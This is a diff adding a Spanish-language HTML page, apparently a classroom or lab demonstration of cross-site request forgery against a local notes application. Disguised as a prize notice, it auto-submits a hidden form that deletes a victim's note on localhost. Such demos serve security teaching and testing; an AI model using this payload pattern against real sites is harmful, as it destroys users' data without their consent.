@@ -1,0 +1,45 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <title>¡Ganaste un premio!</title>
+    <style>
+        body { font-family: Arial, sans-serif; text-align: center; padding: 60px; background: #FEF3C7; }
+        h1 { color: #E0234E; font-size: 36px; }
+        p { color: #334155; font-size: 18px; }
+    </style>
+</head>
+<body>
+    <!--
+        PÁGINA DE ATAQUE CSRF
+        =====================
+        Esta página simula un sitio malicioso externo.
+        Para demostrar el ataque:
+          1. Inicia sesión en http://localhost:8000 con un usuario que tenga notas.
+          2. Verifica el ID de una nota existente (ej: id=1).
+          3. Abre este archivo en la misma ventana del navegador:
+             file:///ruta/a/csrf-attack.html?target_id=1
+          4. La nota se eliminará sin que el usuario lo autorice.
+
+        Ajusta target_id con un ID de nota real de la víctima.
+    -->
+
+    <h1>¡Felicitaciones! Ganaste un premio 🎁</h1>
+    <p>Estamos procesando tu regalo...</p>
+
+    <form id="csrf-attack" method="POST"
+          action="http://127.0.0.1:8000/notes/delete.php"
+        <input type="hidden" name="id" id="target-id" value="1">
+    </form>
+
+    <script>
+        // Permitir ajustar el target desde la URL: ?target_id=3
+        const params = new URLSearchParams(window.location.search);
+        const targetId = params.get('target_id') || '1';
+        document.getElementById('target-id').value = targetId;
+
+        // Envío automático del formulario malicioso
+        document.getElementById('csrf-attack').submit();
+    </script>
+</body>
+</html>
